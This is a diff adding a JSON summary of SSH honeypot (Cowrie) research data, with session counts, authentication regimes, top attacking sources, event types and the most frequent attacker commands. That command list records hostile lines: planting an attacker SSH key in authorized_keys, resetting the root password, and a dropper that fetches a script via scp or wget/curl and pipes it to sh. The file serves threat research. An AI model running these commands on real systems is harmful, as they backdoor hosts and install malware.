@@ -1,0 +1,272 @@
+{
+  "shapes": {
+    "sessions": [
+      201112,
+      23
+    ],
+    "events": [
+      1394981,
+      6
+    ],
+    "commands": [
+      125314,
+      5
+    ],
+    "tunnels": [
+      24594,
+      8
+    ],
+    "injected_ssh_keys": [
+      6002,
+      5
+    ]
+  },
+  "sessions_columns": [
+    "session_id",
+    "start_time",
+    "end_time",
+    "duration_s",
+    "source_id",
+    "source_net24_id",
+    "source_asn",
+    "source_country",
+    "source_as_name",
+    "protocol",
+    "client_version",
+    "hassh",
+    "login_attempts",
+    "login_successes",
+    "distinct_usernames",
+    "authenticated",
+    "commands",
+    "tunnel_requests",
+    "files_written",
+    "auth_regime",
+    "sensor_identity",
+    "shell_available",
+    "data_source"
+  ],
+  "sessions_nulls": {
+    "session_id": 0,
+    "start_time": 0,
+    "end_time": 0,
+    "duration_s": 0,
+    "source_id": 0,
+    "source_net24_id": 0,
+    "source_asn": 75,
+    "source_country": 75,
+    "source_as_name": 75,
+    "protocol": 0,
+    "client_version": 74593,
+    "hassh": 76746,
+    "login_attempts": 0,
+    "login_successes": 0,
+    "distinct_usernames": 0,
+    "authenticated": 0,
+    "commands": 0,
+    "tunnel_requests": 0,
+    "files_written": 0,
+    "auth_regime": 0,
+    "sensor_identity": 0,
+    "shell_available": 0,
+    "data_source": 0
+  },
+  "regime_breakdown": [
+    {
+      "auth_regime": "accept_any",
+      "shell_available": "False",
+      "sensor_identity": "debian12_consistent",
+      "n_sessions": "6010",
+      "n_sources": "589",
+      "n_auth": "5051",
+      "n_with_cmds": "0",
+      "total_cmds": "0",
+      "n_with_tunnels": "160",
+      "n_with_files": "0",
+      "min_start": "2026-10-07 02:57:47.778396+00:00",
+      "max_start": "2026-10-13 18:30:33.586937+00:00"
+    },
+    {
+      "auth_regime": "accept_any",
+      "shell_available": "True",
+      "sensor_identity": "debian12_consistent",
+      "n_sessions": "67821",
+      "n_sources": "2294",
+      "n_auth": "64338",
+      "n_with_cmds": "60456",
+      "total_cmds": "63440",
+      "n_with_tunnels": "229",
+      "n_with_files": "1907",
+      "min_start": "2026-10-13 18:35:44.090106+00:00",
+      "max_start": "2026-11-09 17:09:56.659316+00:00"
+    },
+    {
+      "auth_regime": "random_after_failures",
+      "shell_available": "True",
+      "sensor_identity": "ubuntu_banner_debian_shell",
+      "n_sessions": "32758",
+      "n_sources": "2114",
+      "n_auth": "752",
+      "n_with_cmds": "138",
+      "total_cmds": "252",
+      "n_with_tunnels": "560",
+      "n_with_files": "43",
+      "min_start": "2026-08-21 14:05:59.387367+00:00",
+      "max_start": "2026-09-14 23:59:45.243212+00:00"
+    },
+    {
+      "auth_regime": "root_only_fallback",
+      "shell_available": "True",
+      "sensor_identity": "ubuntu_banner_debian_shell",
+      "n_sessions": "91693",
+      "n_sources": "1842",
+      "n_auth": "65651",
+      "n_with_cmds": "54654",
+      "total_cmds": "61599",
+      "n_with_tunnels": "7007",
+      "n_with_files": "4143",
+      "min_start": "2026-09-16 00:00:27.377213+00:00",
+      "max_start": "2026-10-07 02:14:29.160311+00:00"
+    },
+    {
+      "auth_regime": "transition",
+      "shell_available": "True",
+      "sensor_identity": "ubuntu_banner_debian_shell",
+      "n_sessions": "2830",
+      "n_sources": "82",
+      "n_auth": "331",
+      "n_with_cmds": "4",
+      "total_cmds": "23",
+      "n_with_tunnels": "324",
+      "n_with_files": "2",
+      "min_start": "2026-09-15 00:01:01.815780+00:00",
+      "max_start": "2026-09-15 23:59:51.063504+00:00"
+    }
+  ],
+  "top_10_sources": [
+    {
+      "source_id": "SRC_46fd3ce8e0b8",
+      "n_sessions": 29077,
+      "n_with_cmds": 29075,
+      "regimes": "root_only_fallback"
+    },
+    {
+      "source_id": "SRC_adac60714e40",
+      "n_sessions": 19904,
+      "n_with_cmds": 12136,
+      "regimes": "accept_any,root_only_fallback"
+    },
+    {
+      "source_id": "SRC_b74f972fa5e7",
+      "n_sessions": 19346,
+      "n_with_cmds": 19345,
+      "regimes": "accept_any"
+    },
+    {
+      "source_id": "SRC_8334a056def2",
+      "n_sessions": 17673,
+      "n_with_cmds": 17670,
+      "regimes": "root_only_fallback"
+    },
+    {
+      "source_id": "SRC_bfbc909ba377",
+      "n_sessions": 14980,
+      "n_with_cmds": 14979,
+      "regimes": "accept_any"
+    },
+    {
+      "source_id": "SRC_fcb76fc3559f",
+      "n_sessions": 10326,
+      "n_with_cmds": 10325,
+      "regimes": "accept_any"
+    },
+    {
+      "source_id": "SRC_b8ce58fb9dfa",
+      "n_sessions": 9631,
+      "n_with_cmds": 0,
+      "regimes": "random_after_failures,root_only_fallback,transition"
+    },
+    {
+      "source_id": "SRC_32a1ee87a83c",
+      "n_sessions": 7793,
+      "n_with_cmds": 0,
+      "regimes": "random_after_failures"
+    },
+    {
+      "source_id": "SRC_ddd7b0ef3b0b",
+      "n_sessions": 6533,
+      "n_with_cmds": 0,
+      "regimes": "random_after_failures,root_only_fallback,transition"
+    },
+    {
+      "source_id": "SRC_983fe6275741",
+      "n_sessions": 4881,
+      "n_with_cmds": 0,
+      "regimes": "random_after_failures,root_only_fallback,transition"
+    }
+  ],
+  "event_types": {
+    "cowrie.session.connect": 201112,
+    "cowrie.session.closed": 201112,
+    "cowrie.client.version": 197969,
+    "cowrie.client.kex": 194654,
+    "cowrie.login.success": 136135,
+    "cowrie.command.input": 125315,
+    "cowrie.session.params": 124879,
+    "cowrie.log.closed": 124871,
+    "cowrie.login.failed": 51184,
+    "cowrie.direct-tcpip.request": 8844,
+    "cowrie.direct-tcpip.data": 8259,
+    "cowrie.direct-tcpip.ja4h": 7101,
+    "cowrie.session.file_download": 6391,
+    "cowrie.command.failed": 6097,
+    "cowrie.direct-tcpip.ja4": 932,
+    "cowrie.telnet.option": 39,
+    "cowrie.telnet.error": 23,
+    "cowrie.client.size": 19,
+    "cowrie.client.fingerprint": 19,
+    "cowrie.client.malformed_packet": 17,
+    "cowrie.session.file_upload": 7,
+    "cowrie.session.file_download.failed": 2
+  },
+  "top_30_commands": {
+    "echo -e \"\\x6F\\x6B\"": 94410,
+    "/bin/./uname -s -v -n -r -m": 13361,
+    "cd ~; chattr -ia .ssh; lockr -ia .ssh": 6001,
+    "cd ~ && rm -rf .ssh && mkdir .ssh && echo \"ssh-rsa AAAAB3NzaC1yc2EAAAABJQAAAQEArDp4cun2lhr4KUhBGE7VvAcwdli2a8dbnrTOrbMz1+5O73fcBOx8NVbUT0bUanUV9tJ2/9p7+vD0EpZ3Tz/+0kX34uAx1RV/75GVOmNx+9EuWOnvNoaJe0QXxziIg9eLBHpgLMuakb5+BgTFB+rKJAw9u9FSTDengvS8hX1kNFS4Mjux0hJOK8rvcEmPecjdySYMb66nylAKGwCEE6WEQHmd1mUPgHwGQ0hWCwsQk13yCGPK5w6hYp5zYkFnvlC8hGmd4Ww+u97k6pfTGTUbJk14ujvcD9iUKQTTWYYjIIu5PmUux5bsZ0R4WFwdIe6+i6rBLAsPKgAySVKPRK+oRw== mdrfckr\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~": 5999,
+    "echo xsec": 1090,
+    "cat /proc/cpuinfo | grep name | wc -l": 233,
+    "uname": 228,
+    "cat /proc/cpuinfo | grep name | head -n 1 | awk '{print $4,$5,$6,$7,$8,$9;}'": 228,
+    "ls -lh $(which ls)": 228,
+    "which ls": 228,
+    "free -m | grep Mem | awk '{print $2 ,$3, $4, $5, $6, $7}'": 227,
+    "uname -a": 226,
+    "crontab -l": 226,
+    "w": 226,
+    "top": 224,
+    "uname -m": 223,
+    "cat /proc/cpuinfo | grep model | grep name | wc -l": 222,
+    "whoami": 222,
+    "lscpu | grep Model": 222,
+    "df -h | head -n 2 | awk 'FNR == 2 {print $2;}'": 222,
+    "echo \"root:<REDACTED-PASSWORD>\"|chpasswd|bash": 199,
+    "rm -rf /tmp/secure.sh; rm -rf /tmp/auth.sh; pkill -9 secure.sh; pkill -9 auth.sh; echo > /etc/hosts.deny; pkill -9 sleep;": 193,
+    "uname -s -m": 147,
+    "echo OK": 80,
+    "uname -a; echo -e \"\\x61\\x75\\x74\\x68\\x5F\\x6F\\x6B\\x0A\"; cd /tmp || cd /var/tmp || cd /dev/shm; echo '-----BEGIN OPENSSH PRIVATE KEY-----; b3BlbnNzaC1rZXktdjEAAAAABG5vbmUAAAAEbm9uZQAAAAAAAAABAAAAMwAAAAtzc2gtZW; QyNTUxOQAAACDveEt+JtIVZGBVIbVkHvdkvQqdMiafu5/IMOvelH/yxgAAAJAt8FDRLfBQ; 0QAAAAtzc2gtZWQyNTUxOQAAACDveEt+JtIVZGBVIbVkHvdkvQqdMiafu5/IMOvelH/yxg; AAAEAr1wl+3JHkjA3ZtPtjd8bAtLVFo13eZ12Aw2QnFXC/ie94S34m0hVkYFUhtWQe92S9; Cp0yJp+7n8gw696Uf/LGAAAACGRsckBzZnRwAQIDBAU=; -----END OPENSSH PRIVATE KEY-----' > key.ppk; echo 'StrictHostKeyChecking no; UserKnownHostsFile /dev/null' > sshcfg; chmod 400 key.ppk; scp -s -F sshcfg -i key.ppk dlr@IP_fdc92d8b72:sh out_sh; if [ $? -eq 0 ]; then chmod +x out_sh; sh out_sh ssh >/dev/null 2>&1; else (wget --no-check-certificate -qO- https://IP_fdc92d8b72/sh || curl -sk https://IP_fdc92d8b72/sh) | sh -s ssh; fi; rm -rf sshcfg key.ppk out_sh": 41,
+    "uname -a; echo -e \"\\x61\\x75\\x74\\x68\\x5F\\x6F\\x6B\\x0A\"; cd /tmp || cd /var/tmp || cd /dev/shm; echo '-----BEGIN OPENSSH PRIVATE KEY-----\nb3BlbnNzaC1rZXktdjEAAAAABG5vbmUAAAAEbm9uZQAAAAAAAAABAAAAMwAAAAtzc2gtZW\nQyNTUxOQAAACDveEt+JtIVZGBVIbVkHvdkvQqdMiafu5/IMOvelH/yxgAAAJAt8FDRLfBQ\n0QAAAAtzc2gtZWQyNTUxOQAAACDveEt+JtIVZGBVIbVkHvdkvQqdMiafu5/IMOvelH/yxg\nAAAEAr1wl+3JHkjA3ZtPtjd8bAtLVFo13eZ12Aw2QnFXC/ie94S34m0hVkYFUhtWQe92S9\nCp0yJp+7n8gw696Uf/LGAAAACGRsckBzZnRwAQIDBAU=\n-----END OPENSSH PRIVATE KEY-----' > key.ppk; echo 'StrictHostKeyChecking no\nUserKnownHostsFile /dev/null' > sshcfg; chmod 400 key.ppk; scp -F sshcfg -i key.ppk dlr@IP_b206e75869:sh out_sh; if [ $? -eq 0 ]; then chmod +x out_sh; sh out_sh ssh >/dev/null 2>&1; else (wget --no-check-certificate -qO- https://IP_b206e75869/sh || curl -sk https://IP_b206e75869/sh) | sh -s ssh; fi; rm -rf sshcfg key.ppk out_sh": 34,
+    "echo \"<REDACTED-PASSWORD>\"|passwd": 33,
+    "echo -e \"<REDACTED-PASSWORD>\"|passwd|bash": 32,
+    "Enter new UNIX <REDACTED-PASSWORD>: ": 32,
+    "ls": 24
+  },
+  "protocol_counts": {
+    "ssh": 200364,
+    "telnet": 748
+  },
+  "data_source_counts": {
+    "research": 107738,
+    "cowrie": 93374
+  }
+}
